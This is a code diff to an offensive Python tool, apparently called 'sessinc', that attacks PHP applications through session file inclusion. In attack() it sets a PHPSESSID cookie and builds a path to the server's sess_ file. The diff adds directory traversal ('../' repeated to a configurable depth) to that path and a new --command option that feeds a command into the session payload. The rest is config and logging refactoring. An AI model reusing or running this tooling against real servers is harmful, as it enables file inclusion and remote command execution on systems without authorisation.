@@ -13,7 +13,7 @@ from exploit_utils.http import URL, ContentType, UploadFile
 from requests import Timeout
 
 import sessinc.reporter as reporter
-from sessinc.config import SessincConfig, config, set_config
+from sessinc.config import SessincConfig, load_config
 
 try:
     __version__ = version("sessinc")
@@ -30,6 +30,7 @@ banner = rf"""
 http = exp.http.get_session(pool_size=25)
 log = exp.log.get_logger()
 
+config: SessincConfig = None  # type: ignore
 event = threading.Event()
 
 
@@ -46,13 +47,13 @@ def get_args() -> argparse.Namespace:
     # TODO: 补充 help
     parser.add_argument("--vuln-arg", "-va", help="")
     parser.add_argument("--vuln-field", "-vf", help="")
-    parser.add_argument("--config", "-c", help="")
+    parser.add_argument("--config", help="")
     parser.load_args(
         [
             exp.args.URL,
             exp.args.FILE,
-            exp.args.OUTPUT,
             exp.args.DEBUG,
+            exp.args.COMMAND({"default": ""}),
         ]
     )
     parser.add_argument("--no-report", help="no report", action="store_true")
@@ -127,7 +128,10 @@ def attack(target: URL):
 
     http.cookies.set("PHPSESSID", sessid)
 
-    include_path = (Path(config.session.save_path) / f"sess_{sessid}").as_posix()
+    include_path = (
+        Path("../" * config.session.crossing_depth + config.session.save_path)
+        / f"sess_{sessid}"
+    ).as_posix()
     vuln_arg = config.vuln.arg
     request_config = copy(config.request)
 
@@ -184,7 +188,7 @@ def main() -> None:
         log.error("`--vuln-arg` or `--config` is necessary")
         return
 
-    _config = {"vuln": {}}
+    _config = {"vuln": {}, "session": {}}
     if args.config:
         with open(args.config, "rb") as file:
             _config = tomllib.load(file)
@@ -192,9 +196,12 @@ def main() -> None:
         _config["vuln"]["arg"] = args.vuln_arg
     if args.vuln_field:
         _config["vuln"]["field"] = args.vuln_field
+    if args.command:
+        _config["session"]["command"] = args.command
     log.debug(f"{_config=}")
 
-    set_config(_config)
+    config = load_config(_config)
+    log.debug(f"{config=}")
 
     if not args.no_report:
         report_path: Path = Path(
@@ -202,6 +209,7 @@ def main() -> None:
         )
         report_path.mkdir()
         reporter.set_save_path(report_path)
+        exp.log.add_outputfile(report_path / "output.log")
         log.info(f"report will save at: {report_path}")
     else:
         reporter.close_all()
